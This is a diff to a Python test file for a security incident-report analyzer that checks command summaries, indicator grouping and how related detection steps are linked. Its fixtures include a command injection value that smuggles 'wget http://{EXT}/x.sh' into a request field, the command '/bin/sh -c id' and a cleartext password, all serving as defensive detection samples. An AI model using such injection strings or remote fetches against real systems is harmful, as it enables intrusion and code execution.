@@ -123,6 +123,7 @@ class IncidentReportTest(unittest.TestCase):
                 cmd = next(x for x in self.summary_of(text).splitlines() if "Commands run" in x)
                 self.assertIn(html.escape(f"wget http://{EXT}/x.sh") if name == "html" else f"wget http://{EXT}/x.sh",
                               cmd)
+                self.assertIn("in parameter q of /cgi-bin/x.cgi", cmd)   # where it sat: run, or only carried
 
     def test_a_single_moment_is_one_time_not_a_range(self):
         for name, text in self.both():
@@ -195,6 +196,8 @@ class IncidentReportTest(unittest.TestCase):
                 self.assertIn(EXT, ind)
                 self.assertIn("db-01", ind)
                 self.assertNotIn("203.0.113.7", ind)
+                if name == "md":                              # grouped by the steps that hold them
+                    self.assertIn("| 3, 5 | ip |", ind)
 
     def test_scope_states_criteria_and_inference(self):
         for name, text in self.both():
@@ -257,7 +260,8 @@ class EvidenceTextTest(unittest.TestCase):
         payload, where = incident.isolate(raw, "web.cmd")
         self.assertIn("/bin/sh -c id", payload)
         self.assertNotIn("/v1/chat/completions", payload)
-        self.assertEqual(where, "")
+        # a command carried by a request is not one that ran: the request that carried it stays named
+        self.assertEqual(where, "outside the URL of POST /v1/chat/completions")
 
     def test_context_kept_when_no_space_follows_the_match(self):
         from voyager.analyzers import incident
@@ -286,6 +290,36 @@ class SummaryPartsTest(unittest.TestCase):
                                                    "key AKIA**** app_pass=****", "[key material removed]"])
         self.assertEqual(incident.cred_kinds([s]),
                          ["Authorization header", "app_pass", "access key ID", "private key"])
+
+
+class IndicatorGroupsTest(unittest.TestCase):
+    def test_values_held_by_the_same_steps_share_one_row(self):
+        # field digest: 665 indicator rows, 261 of them held by the same two steps
+        from voyager.analyzers import incident
+        inds = {("ip", "203.0.113.9"): {"ts": [5], "steps": [1, 2]}, ("ip", "198.51.100.1"): {"ts": [2], "steps": [1, 2]},
+                ("url", "http://example.org/a"): {"ts": [3], "steps": [2]}}
+        self.assertEqual(incident.indicator_groups(inds),
+                         [((1, 2), "ip", 2, 5, ["198.51.100.1", "203.0.113.9"]), ((2,), "url", 3, 3, ["http://example.org/a"])])
+
+
+class SameEventsTest(unittest.TestCase):
+    def test_steps_matching_the_same_events_say_so(self):
+        # field digest: an IDS alert, a command and a credential were the same requests, told as one step leading to
+        # the next "0 s later" with a list of shared addresses
+        from voyager.analyzers import incident
+        raw = f'POST /v1/x HTTP/1.1 {{"q":"a; wget http://{EXT}/x.sh","password":"hunter22"}}'
+        other = f'GET /y?z=1 HTTP/1.1 from {EXT}'
+
+        def f(i, rule, title, hits):
+            return {"id": f"d{i}", "rule": rule, "title": title, "source": "web", "t0": 100, "t1": 200, "count": len(hits),
+                    "sev": "high", "criterion": "", "detail": "", "hits": hits}
+        res = {"hits": [{"t": 100, "host": "web-01", "raw": raw}, {"t": 200, "host": "web-01", "raw": raw},
+                        {"t": 150, "host": "web-01", "raw": other}],
+               "findings": [f(1, "web.cmd", "Command injection", [0, 1]), f(2, "leak.secret", "Credential in clear", [1, 2])]}
+        model = incident.build(res, set())
+        text = incident.link_sentence(model["steps"][1])
+        self.assertIn("1 of these events also matched step 1 (Command injection)", text)
+        self.assertNotIn("most likely led to", text)
 
 
 class NoLinkTest(unittest.TestCase):
